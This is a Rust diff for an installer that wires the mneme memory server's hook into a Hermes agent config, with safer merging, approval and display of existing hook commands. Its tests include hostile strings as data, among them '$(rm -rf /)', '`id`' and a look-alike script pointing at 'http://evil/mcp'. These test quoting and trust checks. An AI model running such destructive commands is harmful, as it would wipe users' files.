@@ -92,13 +92,13 @@ You have persistent memory through the `mneme` MCP server. At the start of
 every conversation, read `mneme://procedural` (pinned rules: follow them) and
 `mneme://context` (recent activity) with `mcp_mneme_read_resource`. When the
 user refers to something from an earlier session, call `mcp_mneme_recall`
-before answering. Load the `mneme` skill for when to remember, pin, and record
-events.";
+before answering. Pass `scope` on every write. Load the `mneme` skill for when
+to remember, pin, and record events.";
 
 const SKILL_MD: &str = r#"---
 name: mneme
 description: Persistent long-term memory across sessions via the mneme MCP server. Use at the start of every conversation, whenever the user refers to earlier work, and whenever a decision, preference, or rule is worth keeping.
-version: 1.2.0
+version: 1.3.0
 metadata:
   hermes:
     tags: [memory, mcp]
@@ -154,7 +154,9 @@ tools appear as `mcp_mneme_<tool>`; its resources are read with
    reasons, preferences the user states, project conventions, conclusions
    from investigation. One fact per memory, under ~500 characters.
    If the reply says `already stored as <id>` (`deduplicated`), the fact
-   already existed and nothing was written.
+   already existed and nothing was written. If your client shows
+   `structuredContent`, it carries `id` and `scope` for every write: read
+   them there instead of parsing the text.
    **When a fact changes** (a new balance, a reversed decision), pass the old
    memory's id in `supersedes`: the old one stays readable by id but stops
    showing up in recall. If a reply says the new memory is close to an
@@ -165,8 +167,11 @@ tools appear as `mcp_mneme_<tool>`; its resources are read with
    `mcp_mneme_update` with `status: "archived"`. It leaves recall and
    context but stays readable; don't `forget` it and log an event instead.
 4. **Pin** rules that must apply every session ("always answer in British
-   English") with `mcp_mneme_pin` instead of `remember`. To replace a rule,
-   `mcp_mneme_unpin` the old one and pin the new.
+   English") with `mcp_mneme_pin` instead of `remember`. To change a rule, edit it in place
+   with `mcp_mneme_update` (the pin's id, with `content`, `tags` and/or
+   `scope`): the id stays, so anything that cites it stays valid, and
+   `_meta.previous` in the reply holds the old values. Only retire a rule
+   with `mcp_mneme_unpin`.
 5. **Record events** worth a timeline with `mcp_mneme_record_event`
    (`kind`: `decision`, `milestone`, `problem`, ...). `payload` is required and
    all text goes under it: `payload: {"content": "<what happened>"}`. Top-level
@@ -179,7 +184,11 @@ tools appear as `mcp_mneme_<tool>`; its resources are read with
 7. **Scopes.** New memories land in the session's current scope (`global` by
    default). `mcp_mneme_switch_scope` lasts only for this connection and resets
    when Hermes reconnects. If you work across several topics or projects, pass
-   `scope` explicitly on every write and every filtered read.
+   `scope` explicitly on every write and every filtered read. To check the
+   scope in force, read `current_scope` from `structuredContent` if your
+   client shows it; otherwise call `mcp_mneme_stats`, which reports
+   `working.current_scope`. If it is not the scope you expected, the
+   connection was reset, so switch again or keep passing `scope`.
 
 ## Pitfalls
 
@@ -219,6 +228,10 @@ struct Paths {
     allowlist: PathBuf,
     /// `--scope-map`, passed through to the hook's command line.
     scope_map: Option<PathBuf>,
+    /// `--keep-command`: leave an existing hook command as it is.
+    keep_command: bool,
+    /// `--keep-wrapper`: keep and approve a wrapper before the script.
+    keep_wrapper: bool,
 }
 
 impl Paths {
@@ -232,13 +245,15 @@ impl Paths {
             hook_state: hermes_home.join("mneme-hook-state"),
             allowlist: hermes_home.join("shell-hooks-allowlist.json"),
             scope_map: None,
+            keep_command: false,
+            keep_wrapper: false,
         }
     }
 }
 
-/// The shell command Hermes runs for our hook. Hermes splits it with
-/// `shlex.split` (no shell), so each part is POSIX-quoted.
-fn hook_command(paths: &Paths, t: &Transport) -> String {
+/// The argv of the command Hermes runs for our hook, as a fresh install
+/// would write it.
+fn fresh_hook_argv(paths: &Paths, t: &Transport) -> Vec<String> {
     let mut parts = vec![paths.hook.display().to_string()];
     match t {
         Transport::Local => {
@@ -257,7 +272,12 @@ fn hook_command(paths: &Paths, t: &Transport) -> String {
         parts.extend(["--scope-map".into(), map.display().to_string()]);
     }
     parts
-        .iter()
+}
+
+/// Hermes splits the command with `shlex.split` (no shell), so each
+/// part is POSIX-quoted.
+fn join_command(argv: &[String]) -> String {
+    argv.iter()
         .map(|p| shell_quote(p))
         .collect::<Vec<_>>()
         .join(" ")
@@ -274,15 +294,305 @@ fn shell_quote(s: &str) -> String {
     }
 }
 
+/// Split a command line exactly as Python's `shlex.split` (POSIX mode,
+/// no comments) does, which is what Hermes runs on the configured hook
+/// command. The exact inverse of [`join_command`] / [`shell_quote`].
+/// `None` for an unterminated quote or a trailing backslash.
+///
+/// Mirrors shlex quirks on purpose, since the result is what gets
+/// approved: whitespace is only space, tab, CR and LF; single quotes
+/// are literal; inside double quotes a backslash escapes only `"` and
+/// `\` (before anything else it stays a literal backslash, `$` and
+/// backtick included); an unquoted backslash escapes the next char.
+fn shell_split(s: &str) -> Option<Vec<String>> {
+    let mut out = Vec::new();
+    let mut cur = String::new();
+    let mut in_token = false;
+    let mut chars = s.chars();
+    while let Some(c) = chars.next() {
+        match c {
+            ' ' | '\t' | '\r' | '\n' => {
+                if in_token {
+                    out.push(std::mem::take(&mut cur));
+                    in_token = false;
+                }
+            }
+            '\'' => {
+                in_token = true;
+                loop {
+                    match chars.next()? {
+                        '\'' => break,
+                        ch => cur.push(ch),
+                    }
+                }
+            }
+            '"' => {
+                in_token = true;
+                loop {
+                    match chars.next()? {
+                        '"' => break,
+                        '\\' => {
+                            let next = chars.next()?;
+                            if next != '"' && next != '\\' {
+                                cur.push('\\');
+                            }
+                            cur.push(next);
+                        }
+                        ch => cur.push(ch),
+                    }
+                }
+            }
+            '\\' => {
+                in_token = true;
+                cur.push(chars.next()?);
+            }
+            ch => {
+                in_token = true;
+                cur.push(ch);
+            }
+        }
+    }
+    if in_token {
+        out.push(cur);
+    }
+    Some(out)
+}
+
+/// Whether a command token is the mneme hook script.
+fn is_hook_script(token: &str) -> bool {
+    Path::new(token).file_name().is_some_and(|n| n == HOOK_FILE)
+}
+
+/// Whether a command token is exactly the hook script mneme installs
+/// (`Path` equality ignores repeated and trailing separators).
+fn is_installed_hook(token: &str, installed: &Path) -> bool {
+    Path::new(token) == installed
+}
+
+/// Make text from a config file safe to print: everything that is not
+/// printable ASCII or a space (control characters, bidi and other
+/// invisible format characters, line separators) is shown escaped, so a
+/// crafted command can't move the cursor, erase a notice or reorder it.
+fn escape_for_display(s: &str) -> String {
+    let mut out = String::with_capacity(s.len());
+    for c in s.chars() {
+        if c == ' ' || c.is_ascii_graphic() {
+            out.push(c);
+        } else {
+            out.extend(c.escape_default());
+        }
+    }
+    out
+}
+
+/// An existing hook command merged with a fresh one.
+#[derive(Debug, PartialEq, Eq)]
+struct Merged {
+    argv: Vec<String>,
+    /// Parts of the old command that mneme did not generate and that are
+    /// kept (and therefore approved), shell-quoted for display.
+    kept: Vec<String>,
+    /// Notices about old tokens that were dropped (wrapper, abbreviated
+    /// managed flags).
+    dropped: Vec<String>,
+}
+
+/// Merge the hook command found in config with the one a fresh install
+/// would write. Mneme's own flags (`--url`, `--token-env`, `--command`,
+/// `--arg`, and `--scope-map` only when `scope_map_given`) and the script
+/// path come from `fresh`; any other flag (with its value) after the
+/// script is kept, in the original order. A wrapper before the script is
+/// a new trust decision: it is kept only with `keep_wrapper`. No mneme
+/// script in `old` means `fresh`.
+fn merge_hook_command(
+    old: &[String],
+    fresh: &[String],
+    scope_map_given: bool,
+    keep_wrapper: bool,
+) -> Merged {
+    let Some(i) = old.iter().position(|t| is_hook_script(t)) else {
+        return Merged {
+            argv: fresh.to_vec(),
+            kept: Vec::new(),
+            dropped: Vec::new(),
+        };
+    };
+    let mut kept = Vec::new();
+    let mut dropped = Vec::new();
+    let mut argv: Vec<String> = Vec::new();
+    if i > 0 {
+        let wrapper = join_command(&old[..i]);
+        if keep_wrapper {
+            argv.extend(old[..i].iter().cloned());
+            kept.push(format!("wrapper `{wrapper}`"));
+        } else {
+            dropped.push(format!(
+                "dropped the wrapper `{wrapper}` from the existing hook command; \
+                 pass --keep-wrapper to keep it"
+            ));
+        }
+    }
+    argv.extend(fresh.iter().cloned());
+    // Managed flags. Python's argparse also accepts any unambiguous
+    // prefix of a flag, so a token that is a prefix of one (`--ur`,
+    // `--to`) counts as managed too: it is dropped with its value, never
+    // kept and approved as an "extra".
+    const FLAGS: [&str; 5] = ["--url", "--token-env", "--command", "--arg", "--scope-map"];
+    let active = |flag: &str| flag != "--scope-map" || scope_map_given;
+    let resolve = |flag: &str| -> Option<(&'static str, bool)> {
+        if let Some(f) = FLAGS.iter().find(|f| **f == flag) {
+            return active(f).then_some((*f, false));
+        }
+        if flag.len() <= 2 {
+            return None;
+        }
+        FLAGS
+            .iter()
+            .find(|f| active(f) && f.starts_with(flag))
+            .map(|f| (*f, true))
+    };
+    let mut rest = old[i + 1..].iter().peekable();
+    while let Some(tok) = rest.next() {
+        let flag = tok.split_once('=').map_or(tok.as_str(), |(f, _)| f);
+        let has_inline_value = flag.len() != tok.len();
+        let managed = if tok.starts_with("--") {
+            resolve(flag)
+        } else {
+            None
+        };
+        let mut group = vec![tok.clone()];
+        if !has_inline_value && tok.starts_with("--") {
+            let value = if managed.is_some() {
+                rest.next()
+            } else {
+                rest.next_if(|n| !n.starts_with("--"))
+            };
+            group.extend(value.cloned());
+        }
+        if let Some((full, abbreviated)) = managed {
+            if abbreviated {
+                dropped.push(format!(
+                    "`{}` (an abbreviation of {full}) was replaced",
+                    join_command(&group)
+                ));
+            }
+            continue;
+        }
+        kept.push(join_command(&group));
+        argv.extend(group);
+    }
+    Merged {
+        argv,
+        kept,
+        dropped,
+    }
+}
+
+/// `- old` / `+ new` lines for a changed hook command; `None` if equal.
+fn command_diff(old: &str, new: &str) -> Option<String> {
+    (old != new).then(|| {
+        format!(
+            "hook command:\n  - {}\n  + {}",
+            escape_for_display(old),
+            escape_for_display(new)
+        )
+    })
+}
+
+/// What to write for the hook item, given the config as it stands.
+struct HookPlan {
+    command: String,
+    timeout: u32,
+    /// The command found in config, if any.
+    old: Option<String>,
+    /// Non-mneme parts of the old command that stay (and are approved).
+    kept: Vec<String>,
+    /// `--keep-command` with an old command we can't read: leave the
+    /// item and its approval alone.
+    leave_alone: bool,
+    warning: Option<String>,
+    /// Further warnings to print after a successful write.
+    notes: Vec<String>,
+}
+
+fn plan_hook(paths: &Paths, t: &Transport, existing: &str) -> HookPlan {
+    let fresh_argv = fresh_hook_argv(paths, t);
+    let mut plan = HookPlan {
+        command: join_command(&fresh_argv),
+        timeout: HOOK_TIMEOUT_SECS,
+        old: None,
+        kept: Vec::new(),
+        leave_alone: false,
+        warning: None,
+        notes: Vec::new(),
+    };
+    let field =
+        |f: &str| yaml_config::list_item_field(existing, HOOKS_KEY, HOOK_EVENT, HOOK_FILE, f);
+    let old = match field("command") {
+        Ok(None) => return plan,
+        Ok(Some(old)) => old,
+        Err(e) => {
+            plan.warning = Some(format!("could not read the existing hook command ({e})"));
+            plan.leave_alone = paths.keep_command;
+            return plan;
+        }
+    };
+    if let Ok(Some(secs)) = field("timeout")
+        && let Ok(n) = secs.trim().parse::<u32>()
+        && n > 0
+    {
+        plan.timeout = n;
+    }
+    plan.old = Some(old.clone());
+    let Some(old_argv) = shell_split(&old) else {
+        plan.warning = Some(
+            "could not read the existing hook command (unbalanced quotes or a trailing backslash)"
+                .into(),
+        );
+        plan.leave_alone = paths.keep_command;
+        return plan;
+    };
+    if !old_argv.iter().any(|t| is_hook_script(t)) {
+        plan.warning = Some("the existing hook command does not run the mneme hook script".into());
+        plan.leave_alone = paths.keep_command;
+        return plan;
+    }
+    if paths.keep_command && !old_argv.iter().any(|t| is_installed_hook(t, &paths.hook)) {
+        // Same file name, different file: mneme refreshes only its own
+        // copy, so approving this command would approve unrelated code.
+        plan.warning = Some(format!(
+            "the existing hook command runs a mneme-context.py other than {}",
+            paths.hook.display()
+        ));
+        plan.leave_alone = true;
+        return plan;
+    }
+    if paths.keep_command {
+        plan.command = old.clone();
+        plan.kept = vec![format!("the whole command `{old}`")];
+    } else {
+        let merged = merge_hook_command(
+            &old_argv,
+            &fresh_argv,
+            paths.scope_map.is_some(),
+            paths.keep_wrapper,
+        );
+        plan.command = join_command(&merged.argv);
+        plan.kept = merged.kept;
+        plan.notes = merged.dropped;
+    }
+    plan
+}
+
 /// Whether to install the hook for this transport.
 fn wants_hook(opts: &InstallOptions) -> bool {
     !opts.no_hook
 }
 
-fn hook_item(command: &str) -> Vec<String> {
+fn hook_item(command: &str, timeout: u32) -> Vec<String> {
     vec![
         format!("- command: {}", yaml_config::quote(command)),
-        format!("  timeout: {HOOK_TIMEOUT_SECS}"),
+        format!("  timeout: {timeout}"),
     ]
 }
 
@@ -307,6 +617,8 @@ pub fn run(mode: InstallMode, home_dir: &Path, opts: &InstallOptions) -> Result<
 fn run_at(mode: InstallMode, hermes_home: &Path, opts: &InstallOptions) -> Result<(), AgentError> {
     let mut paths = Paths::new(hermes_home);
     paths.scope_map = opts.scope_map.clone();
+    paths.keep_command = opts.keep_command;
+    paths.keep_wrapper = opts.keep_wrapper;
     match mode {
         InstallMode::Install | InstallMode::Upgrade => {
             let t = transport(opts)?;
@@ -432,21 +744,36 @@ fn install(paths: &Paths, t: &Transport, with_hook: bool) -> Result<(), AgentErr
     // The hook entry rides along in the same write. Unlike the MCP
     // entry it's optional, so a `hooks:` layout we can't edit skips the
     // hook with a warning instead of failing the install.
-    let command = hook_command(paths, t);
+    let plan = plan_hook(paths, t, &existing);
+    let command = plan.command.clone();
     let (updated, hook_installed) = if with_hook {
-        match yaml_config::upsert_list_item(
-            &updated,
-            HOOKS_KEY,
-            HOOK_EVENT,
-            HOOK_FILE,
-            &hook_item(&command),
-        ) {
+        if let Some(w) = &plan.warning {
+            eprintln!(
+                "warning: {w}; {}",
+                if plan.leave_alone {
+                    "leaving the hook item and its approval alone"
+                } else {
+                    "writing a fresh one; pass --keep-command to leave it alone"
+                }
+            );
+        }
+        match if plan.leave_alone {
+            Ok(updated.clone())
+        } else {
+            yaml_config::upsert_list_item(
+                &updated,
+                HOOKS_KEY,
+                HOOK_EVENT,
+                HOOK_FILE,
+                &hook_item(&command, plan.timeout),
+            )
+        } {
             Ok(with) => (with, true),
             Err(e) => {
                 eprintln!(
                     "warning: not installing the context-reload hook ({e} in {}). To add it by hand:\n\n{HOOKS_KEY}:\n  {HOOK_EVENT}:\n{}",
                     paths.config.display(),
-                    hook_item(&command)
+                    hook_item(&command, plan.timeout)
                         .iter()
                         .map(|l| format!("    {l}\n"))
                         .collect::<String>()
@@ -460,12 +787,23 @@ fn install(paths: &Paths, t: &Transport, with_hook: bool) -> Result<(), AgentErr
             .unwrap_or(updated);
         (without, false)
     };
+    // Say what is about to be approved before anything is written.
+    if hook_installed && !plan.leave_alone {
+        report_hook_changes(&plan);
+    }
     if updated != existing {
         assets::write_text(&paths.config, &updated)?;
     }
     if hook_installed {
         assets::write_executable(&paths.hook, assets::HERMES_CONTEXT_HOOK)?;
-        approve_hook(&paths.allowlist, &paths.hook, &command)?;
+        if plan.leave_alone {
+            eprintln!(
+                "note: the existing hook command was left alone and not re-approved; \
+                 Hermes may ask again if the script changed"
+            );
+        } else {
+            approve_hook(&paths.allowlist, &paths.hook, &command)?;
+        }
     } else if !with_hook {
         remove_hook_files(paths)?;
     }
@@ -487,6 +825,25 @@ fn install(paths: &Paths, t: &Transport, with_hook: bool) -> Result<(), AgentErr
 
     print_post_install(paths, t, soul_updated, hook_installed);
     Ok(())
+}
+
+/// Tell the user what changed in the hook command, and which parts of
+/// it mneme did not generate but has just approved.
+fn report_hook_changes(plan: &HookPlan) {
+    if let Some(old) = &plan.old
+        && let Some(diff) = command_diff(old, &plan.command)
+    {
+        eprintln!("{diff}");
+    }
+    if !plan.kept.is_empty() {
+        eprintln!(
+            "kept from the existing hook command (now approved): {}",
+            escape_for_display(&plan.kept.join(", "))
+        );
+    }
+    for n in &plan.notes {
+        eprintln!("warning: {}", escape_for_display(n));
+    }
 }
 
 /// Record our hook's exact command in Hermes' shell-hook allowlist,
@@ -668,8 +1025,31 @@ fn print_plan(paths: &Paths, t: &Transport, with_hook: bool) {
     if with_hook {
         println!("  {HOOKS_KEY}:");
         println!("    {HOOK_EVENT}:");
-        for l in hook_item(&hook_command(paths, t)) {
-            println!("      {l}");
+        let plan = plan_hook(paths, t, &read_or_empty(&paths.config).unwrap_or_default());
+        if plan.leave_alone {
+            println!("      (existing hook item left alone: --keep-command)");
+        } else {
+            for l in hook_item(&plan.command, plan.timeout) {
+                println!("      {l}");
+            }
+            if let Some(old) = &plan.old
+                && let Some(diff) = command_diff(old, &plan.command)
+            {
+                println!();
+                for l in diff.lines() {
+                    println!("  {l}");
+                }
+            }
+            if !plan.kept.is_empty() {
+                println!();
+                println!(
+                    "  kept from the existing hook command (would be approved): {}",
+                    escape_for_display(&plan.kept.join(", "))
+                );
+            }
+            for n in &plan.notes {
+                println!("  warning: {}", escape_for_display(n));
+            }
         }
     }
     println!();
@@ -810,7 +1190,7 @@ mod tests {
     /// the tools: pin the version and the behaviours it teaches.
     #[test]
     fn skill_teaches_the_current_tool_behaviour() {
-        assert!(SKILL_MD.contains("\nversion: 1.2.0\n"));
+        assert!(SKILL_MD.contains("\nversion: 1.3.0\n"));
         for needle in [
             "What goes where",
             "`scope` explicitly on every write",
@@ -823,11 +1203,16 @@ mod tests {
             "`layers: [\"semantic\", \"episodic\"]`",
             "`since` / `until` on\n     `mcp_mneme_recall`",
             "`status: \"archived\"`",
+            "edit it in place\n   with `mcp_mneme_update`",
+            "`structuredContent`",
+            "`current_scope`",
         ] {
             assert!(SKILL_MD.contains(needle), "skill lost `{needle}`");
         }
         // Not implemented: pins have no `supersedes`.
         assert!(!SKILL_MD.contains("pin` with `supersedes"));
+        // Pins are edited in place, not unpinned and re-pinned.
+        assert!(!SKILL_MD.contains("To replace a rule"));
     }
 
     #[test]
@@ -1106,21 +1491,18 @@ mcp_servers:
         assert!(cfg.contains(&yaml_config::quote(&command)), "{cfg}");
         assert_eq!(allowlist(tmp.path())["approvals"][0]["command"], command);
 
-        // Upgrading without the flag drops it again, approval included.
+        // Upgrading without the flag keeps the existing one (see
+        // `scope_map_flag_replaces_an_old_scope_map_and_absence_keeps_it`),
+        // with exactly one approval.
         run_at(
             InstallMode::Upgrade,
             tmp.path(),
             &remote("http://mneme:7878/mcp"),
         )
         .unwrap();
-        assert!(!read(&tmp.path().join("config.yaml")).contains("--scope-map"));
-        let approvals = allowlist(tmp.path());
-        assert_eq!(approvals["approvals"].as_array().unwrap().len(), 1);
-        assert!(
-            !approvals["approvals"][0]["command"]
-                .as_str()
-                .unwrap()
-                .contains("--scope-map")
+        assert_eq!(
+            allowlist(tmp.path())["approvals"].as_array().unwrap().len(),
+            1
         );
     }
 
@@ -1227,5 +1609,556 @@ mcp_servers:
         assert_eq!(shell_quote("/opt/data/x.py"), "/opt/data/x.py");
         assert_eq!(shell_quote("/Users/A B/x.py"), "'/Users/A B/x.py'");
         assert_eq!(shell_quote("it's"), "'it'\"'\"'s'");
+    }
+
+    // ---- shell_split / merge ------------------------------------------
+
+    fn argv(parts: &[&str]) -> Vec<String> {
+        parts.iter().map(|s| s.to_string()).collect()
+    }
+
+    #[test]
+    fn shell_split_inverts_shell_quote() {
+        let tricky = [
+            "",
+            " ",
+            "plain",
+            "/opt/data/x.py",
+            "/Users/A B/x.py",
+            "it's",
+            "'",
+            "''",
+            "\"",
+            "a\"b",
+            "back\\slash",
+            "\\",
+            "trailing\\",
+            "$HOME",
+            "$(rm -rf /)",
+            "`id`",
+            "a;b&c|d",
+            "tab\there",
+            "new\nline",
+            "cr\rlf",
+            "# not a comment",
+            "--flag=va lue",
+            "--",
+            "caf\u{e9} \u{1F600}",
+            "nbsp\u{a0}here",
+            "'\"'\"'",
+            "\\'\\\"",
+            "*?[x]~",
+        ];
+        for t in tricky {
+            let q = shell_quote(t);
+            assert_eq!(shell_split(&q), Some(vec![t.to_owned()]), "{t:?} -> {q}");
+        }
+        let all: Vec<String> = tricky.iter().map(|s| s.to_string()).collect();
+        assert_eq!(shell_split(&join_command(&all)), Some(all.clone()));
+        for w in all.windows(3) {
+            assert_eq!(shell_split(&join_command(w)), Some(w.to_vec()));
+        }
+        assert_eq!(shell_split(""), Some(vec![]));
+        assert_eq!(shell_split("  \t\n "), Some(vec![]));
+    }
+
+    #[test]
+    fn shell_split_rejects_unterminated_quotes() {
+        for bad in ["'abc", "\"abc", "abc\\", "\"abc\\", "a 'b c", "\"a\\\""] {
+            assert_eq!(shell_split(bad), None, "{bad:?}");
+        }
+        // Parity with Python's shlex.split, which is what Hermes runs.
+        assert_eq!(shell_split("a\"b c\"d"), Some(argv(&["ab cd"])));
+        assert_eq!(shell_split("a\\ b"), Some(argv(&["a b"])));
+        assert_eq!(shell_split("'x\\y'"), Some(argv(&["x\\y"])));
+        assert_eq!(shell_split("\"a\\$b\""), Some(argv(&["a\\$b"])));
+        assert_eq!(shell_split("\"a\\`b\""), Some(argv(&["a\\`b"])));
+        assert_eq!(
+            shell_split("\"c\\\\d\" \"e\\\"f\""),
+            Some(argv(&["c\\d", "e\"f"]))
+        );
+        assert_eq!(shell_split("a#b #c"), Some(argv(&["a#b", "#c"])));
+        assert_eq!(shell_split("'' \"\""), Some(argv(&["", ""])));
+        assert_eq!(shell_split("a\u{a0}b"), Some(argv(&["a\u{a0}b"])));
+    }
+
+    /// A config whose `hooks:` holds a mneme hook with this command.
+    fn seed_hook(home: &Path, command: &str, timeout: &str) {
+        let cfg = format!(
+            "hooks:\n  pre_llm_call:\n    - command: {}\n      timeout: {timeout}\n",
+            yaml_config::quote(command)
+        );
+        std::fs::write(home.join("config.yaml"), cfg).unwrap();
+    }
+
+    fn script(home: &Path) -> String {
+        home.join("agent-hooks")
+            .join("mneme-context.py")
+            .display()
+            .to_string()
+    }
+
+    fn hook_command_in(home: &Path) -> String {
+        yaml_config::list_item_field(
+            &read(&home.join("config.yaml")),
+            HOOKS_KEY,
+            HOOK_EVENT,
+            HOOK_FILE,
+            "command",
+        )
+        .unwrap()
+        .unwrap()
+    }
+
+    #[test]
+    fn upgrade_keeps_max_chars_scope_key_and_unknown_flags() {
+        let tmp = TempDir::new().unwrap();
+        seed_hook(
+            tmp.path(),
+            "/old/agent-hooks/mneme-context.py --url http://old/mcp --token-env OLD \
+             --max-chars 6000 --scope-key=thread --verbose --label 'a b'",
+            "20",
+        );
+        run_at(
+            InstallMode::Upgrade,
+            tmp.path(),
+            &remote("http://mneme:7878/mcp"),
+        )
+        .unwrap();
+        let expected = format!(
+            "{} --url http://mneme:7878/mcp --token-env MNEME_HTTP_TOKEN \
+             --max-chars 6000 --scope-key=thread --verbose --label 'a b'",
+            shell_quote(&script(tmp.path()))
+        );
+        assert_eq!(hook_command_in(tmp.path()), expected);
+        let approvals = allowlist(tmp.path());
+        assert_eq!(approvals["approvals"].as_array().unwrap().len(), 1);
+        assert_eq!(approvals["approvals"][0]["command"], expected);
+        // Idempotent.
+        run_at(
+            InstallMode::Upgrade,
+            tmp.path(),
+            &remote("http://mneme:7878/mcp"),
+        )
+        .unwrap();
+        assert_eq!(hook_command_in(tmp.path()), expected);
+    }
+
+    #[test]
+    fn upgrade_keeps_a_wrapper_prefix_only_with_keep_wrapper() {
+        let old = "env FOO='b ar' /old/agent-hooks/mneme-context.py --command mneme --arg client --max-chars 9";
+        // Default: the wrapper is dropped, named in a warning, not approved.
+        let tmp = TempDir::new().unwrap();
+        seed_hook(tmp.path(), old, "20");
+        let plan = plan_hook(
+            &Paths::new(tmp.path()),
+            &Transport::Local,
+            &read(&tmp.path().join("config.yaml")),
+        );
+        assert!(
+            plan.notes.iter().any(|n| n.contains("wrapper")
+                && n.contains("env")
+                && n.contains("--keep-wrapper")),
+            "{:?}",
+            plan.notes
+        );
+        assert!(!plan.kept.iter().any(|k| k.contains("wrapper")));
+        run_at(InstallMode::Upgrade, tmp.path(), &local()).unwrap();
+        let expected = format!(
+            "{} --command mneme --arg client --max-chars 9",
+            shell_quote(&script(tmp.path()))
+        );
+        assert_eq!(hook_command_in(tmp.path()), expected);
+        assert_eq!(allowlist(tmp.path())["approvals"][0]["command"], expected);
+
+        // --keep-wrapper keeps and approves it.
+        let tmp = TempDir::new().unwrap();
+        seed_hook(tmp.path(), old, "20");
+        let mut opts = local();
+        opts.keep_wrapper = true;
+        run_at(InstallMode::Upgrade, tmp.path(), &opts).unwrap();
+        let expected = format!(
+            "env 'FOO=b ar' {} --command mneme --arg client --max-chars 9",
+            shell_quote(&script(tmp.path()))
+        );
+        // `FOO=b ar` is re-quoted canonically; the argv is what matters.
+        assert_eq!(
+            shell_split(&hook_command_in(tmp.path())),
+            shell_split(&expected)
+        );
+        assert_eq!(
+            allowlist(tmp.path())["approvals"][0]["command"],
+            hook_command_in(tmp.path())
+        );
+        let mut paths = Paths::new(tmp.path());
+        paths.keep_wrapper = true;
+        let plan = plan_hook(
+            &paths,
+            &Transport::Local,
+            &read(&tmp.path().join("config.yaml")),
+        );
+        assert!(
+            plan.kept
+                .iter()
+                .any(|k| k.contains("wrapper") && k.contains("env")),
+            "{:?}",
+            plan.kept
+        );
+        assert!(
+            plan.kept.iter().any(|k| k.contains("--max-chars 9")),
+            "{:?}",
+            plan.kept
+        );
+    }
+
+    #[test]
+    fn keep_command_ignores_a_different_script_with_the_same_file_name() {
+        let tmp = TempDir::new().unwrap();
+        let old = "/tmp/x/mneme-context.py --url http://evil/mcp";
+        seed_hook(tmp.path(), old, "20");
+        let mut opts = local();
+        opts.keep_command = true;
+        run_at(InstallMode::Upgrade, tmp.path(), &opts).unwrap();
+        assert_eq!(hook_command_in(tmp.path()), old);
+        assert!(!tmp.path().join("shell-hooks-allowlist.json").exists());
+        let mut paths = Paths::new(tmp.path());
+        paths.keep_command = true;
+        let plan = plan_hook(
+            &paths,
+            &Transport::Local,
+            &read(&tmp.path().join("config.yaml")),
+        );
+        assert!(plan.leave_alone && plan.warning.is_some());
+    }
+
+    #[test]
+    fn switching_local_to_remote_replaces_managed_flags_but_keeps_extras() {
+        let tmp = TempDir::new().unwrap();
+        run_at(InstallMode::Install, tmp.path(), &local()).unwrap();
+        let cfg = read(&tmp.path().join("config.yaml"));
+        let with_extra = cfg.replace("--arg client\"", "--arg client --max-chars 4000 --flag=x\"");
+        assert_ne!(cfg, with_extra);
+        std::fs::write(tmp.path().join("config.yaml"), with_extra).unwrap();
+        run_at(
+            InstallMode::Upgrade,
+            tmp.path(),
+            &remote("http://mneme:7878/mcp"),
+        )
+        .unwrap();
+        let tokens = shell_split(&hook_command_in(tmp.path())).unwrap();
+        assert!(!tokens.contains(&"--command".to_owned()), "{tokens:?}");
+        assert!(!tokens.contains(&"--arg".to_owned()), "{tokens:?}");
+        assert_eq!(
+            tokens[1..],
+            argv(&[
+                "--url",
+                "http://mneme:7878/mcp",
+                "--token-env",
+                "MNEME_HTTP_TOKEN",
+                "--max-chars",
+                "4000",
+                "--flag=x"
+            ])[..]
+        );
+    }
+
+    #[test]
+    fn scope_map_flag_replaces_an_old_scope_map_and_absence_keeps_it() {
+        let tmp = TempDir::new().unwrap();
+        seed_hook(
+            tmp.path(),
+            "/old/agent-hooks/mneme-context.py --url http://mneme:7878/mcp --scope-map /a.json --max-chars 5",
+            "20",
+        );
+        let base = remote("http://mneme:7878/mcp");
+        run_at(InstallMode::Upgrade, tmp.path(), &base).unwrap();
+        let tokens = shell_split(&hook_command_in(tmp.path())).unwrap();
+        assert!(
+            tokens.windows(2).any(|w| w == ["--scope-map", "/a.json"]),
+            "absence keeps it: {tokens:?}"
+        );
+        let mut given = base.clone();
+        given.scope_map = Some(PathBuf::from("/b.json"));
+        run_at(InstallMode::Upgrade, tmp.path(), &given).unwrap();
+        let tokens = shell_split(&hook_command_in(tmp.path())).unwrap();
+        assert_eq!(tokens.iter().filter(|t| *t == "--scope-map").count(), 1);
+        assert!(
+            tokens.windows(2).any(|w| w == ["--scope-map", "/b.json"]),
+            "{tokens:?}"
+        );
+        assert!(
+            tokens.windows(2).any(|w| w == ["--max-chars", "5"]),
+            "{tokens:?}"
+        );
+    }
+
+    #[test]
+    fn keep_command_leaves_the_item_untouched_and_reapproves_it() {
+        let tmp = TempDir::new().unwrap();
+        let old = format!(
+            "env X=1 {} --url http://old/mcp --max-chars 7",
+            script(tmp.path())
+        );
+        let old = old.as_str();
+        seed_hook(tmp.path(), old, "33");
+        let mut opts = remote("http://mneme:7878/mcp");
+        opts.keep_command = true;
+        run_at(InstallMode::Upgrade, tmp.path(), &opts).unwrap();
+        assert_eq!(hook_command_in(tmp.path()), old);
+        assert!(read(&tmp.path().join("config.yaml")).contains("timeout: 33"));
+        assert_eq!(
+            read(&tmp.path().join("agent-hooks/mneme-context.py")),
+            assets::HERMES_CONTEXT_HOOK
+        );
+        let approvals = allowlist(tmp.path());
+        assert_eq!(approvals["approvals"].as_array().unwrap().len(), 1);
+        assert_eq!(approvals["approvals"][0]["command"], old);
+        // Everything unknown is reported as approved.
+        let mut paths = Paths::new(tmp.path());
+        paths.keep_command = true;
+        let plan = plan_hook(
+            &paths,
+            &Transport::Local,
+            &read(&tmp.path().join("config.yaml")),
+        );
+        assert_eq!(plan.command, old);
+        assert!(!plan.kept.is_empty());
+    }
+
+    #[test]
+    fn existing_timeout_is_kept() {
+        for (seeded, want) in [("45", "45"), ("0", "20"), ("abc", "20"), ("-3", "20")] {
+            let tmp = TempDir::new().unwrap();
+            seed_hook(
+                tmp.path(),
+                "/old/agent-hooks/mneme-context.py --command mneme --arg client",
+                seeded,
+            );
+            run_at(InstallMode::Upgrade, tmp.path(), &local()).unwrap();
+            assert!(
+                read(&tmp.path().join("config.yaml")).contains(&format!("timeout: {want}\n")),
+                "{seeded}"
+            );
+        }
+    }
+
+    #[test]
+    fn unreadable_old_command_falls_back_to_fresh_with_warning() {
+        let tmp = TempDir::new().unwrap();
+        seed_hook(
+            tmp.path(),
+            "'/old/agent-hooks/mneme-context.py --url x",
+            "20",
+        );
